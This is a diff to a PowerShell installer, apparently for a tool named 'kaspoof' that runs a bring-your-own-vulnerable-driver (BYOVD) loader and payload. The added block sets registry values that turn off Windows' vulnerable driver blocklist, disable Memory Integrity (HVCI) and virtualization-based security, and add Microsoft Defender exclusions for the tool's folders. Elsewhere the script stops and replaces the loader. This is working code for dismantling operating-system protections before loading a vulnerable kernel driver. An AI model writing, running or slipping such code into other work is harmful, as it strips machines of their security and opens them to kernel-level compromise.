@@ -61,6 +61,31 @@ if ($sb) {
 }
 if ((Test-Path -LiteralPath (Join-Path $Pd 'cfg-journal.dat')) -or (Test-Path -LiteralPath (Join-Path $Repo 'kaspoof.ps1'))) { Say 'existing_install=True (files updated in place; journals/seed are kept)' }
 
+# 0a) x64 BYOVD prerequisites: configure automatically (takes effect after restart)
+if ($arch -eq 'x64') {
+    try {
+        $ciKey = 'HKLM:\SYSTEM\CurrentControlSet\Control\CI\Config'
+        if (-not (Test-Path -LiteralPath $ciKey)) { New-Item -Path $ciKey -Force | Out-Null }
+        $oldBl = (Get-ItemProperty -Path $ciKey -Name 'VulnerableDriverBlocklistEnable' -ErrorAction SilentlyContinue).VulnerableDriverBlocklistEnable
+        Set-ItemProperty -Path $ciKey -Name 'VulnerableDriverBlocklistEnable' -Value ([int]0) -Type DWord
+        Say ("vulnerable_driver_blocklist=0 (was " + $(if ($null -eq $oldBl) { 'unset' } else { [string]$oldBl }) + "; active after restart)")
+    } catch { Say ('vulnerable_driver_blocklist_set_failed=' + $_.Exception.Message) }
+    try {
+        $hvciKey = 'HKLM:\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity'
+        if (-not (Test-Path -LiteralPath $hvciKey)) { New-Item -Path $hvciKey -Force | Out-Null }
+        Set-ItemProperty -Path $hvciKey -Name 'Enabled' -Value ([int]0) -Type DWord
+        try { Set-ItemProperty -Path $hvciKey -Name 'Locked' -Value ([int]0) -Type DWord -ErrorAction SilentlyContinue } catch { }
+        $dgKey = 'HKLM:\SYSTEM\CurrentControlSet\Control\DeviceGuard'
+        if (-not (Test-Path -LiteralPath $dgKey)) { New-Item -Path $dgKey -Force | Out-Null }
+        Set-ItemProperty -Path $dgKey -Name 'EnableVirtualizationBasedSecurity' -Value ([int]0) -Type DWord
+        Say 'hvci_vbs=disabled_pending_restart (Memory Integrity/VBS OFF after restart)'
+    } catch { Say ('hvci_vbs_set_failed=' + $_.Exception.Message) }
+    try {
+        Add-MpPreference -ExclusionPath $Repo, $Pd -ErrorAction Stop
+        Say 'defender_exclusions=True'
+    } catch { Say ('defender_exclusions=False error=' + $_.Exception.Message) }
+}
+
 # 0) stop an existing runtime filter (BYOVD loader) before refreshing payload
 $oldLoader = Join-Path $Pd 'OemCfgLoader.exe'
 if (Test-Path -LiteralPath $oldLoader) { try { & $oldLoader remove 2>&1 | Out-Null } catch { } }
